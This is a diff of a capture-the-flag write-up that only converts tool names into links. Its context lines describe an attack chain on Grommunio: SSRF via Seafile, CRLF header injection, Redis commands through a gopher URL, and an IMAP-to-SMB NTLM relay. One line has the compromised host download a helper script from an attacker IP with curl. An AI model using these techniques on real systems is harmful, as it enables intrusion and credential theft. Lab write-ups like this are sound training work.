@@ -61,7 +61,7 @@ The route value registers `/ctf` and includes this uploaded file:
 
 The Seafile integration supplied the SSRF. To make its expected API replies controllable, the helper imports a draft EML with attachments whose `Content-Location` headers match the Seafile API paths. It then creates a Seafile account pointing back at Grommunio’s `download_attachment` handler. CRLFs in the Seafile password field add Deborah’s session cookie and matching User-Agent to that internal request. The Seafile file response is a gopher URL carrying Redis `SETEX`/`DEL` commands.
 
-The complete working foothold helper (`tools/foothold.py`) uploads the PHP file, imports the mocked Seafile replies, creates the account, sets the route for 20 seconds, triggers the SSRF, runs a command, then deletes the route.
+The complete working foothold helper ([`tools/foothold.py`](tools/foothold.py)) uploads the PHP file, imports the mocked Seafile replies, creates the account, sets the route for 20 seconds, triggers the SSRF, runs a command, then deletes the route.
 
 ```bash
 python3 -m venv .venv
@@ -210,14 +210,14 @@ A small PySocks scan confirmed DC01’s LDAP/Kerberos/SMB services and WS02’s 
 
 WS02 periodically connected to MAIL over IMAP and authenticated using NTLM. I replaced the IMAP listener briefly with a STARTTLS-capable relay shim that forwards the NTLM Type 1 and Type 3 messages to an Impacket broker. The broker relays the exchange to WS02 SMB (`172.16.20.15:445`), where SMB signing is disabled.
 
-The broker is `tools/imap_relay_broker.py`. On the attacker, install its dependencies and start it:
+The broker is [`tools/imap_relay_broker.py`](tools/imap_relay_broker.py). On the attacker, install its dependencies and start it:
 
 ```bash
 python3 -m pip install impacket PySocks
 python3 tools/imap_relay_broker.py
 ```
 
-The capture helper is `tools/imap_capture.py`. On MAIL, while holding the root shell:
+The capture helper is [`tools/imap_capture.py`](tools/imap_capture.py). On MAIL, while holding the root shell:
 
 ```bash
 curl -fsS http://<TUN0_IP>:8010/imap_capture.py -o /tmp/imap_capture.py
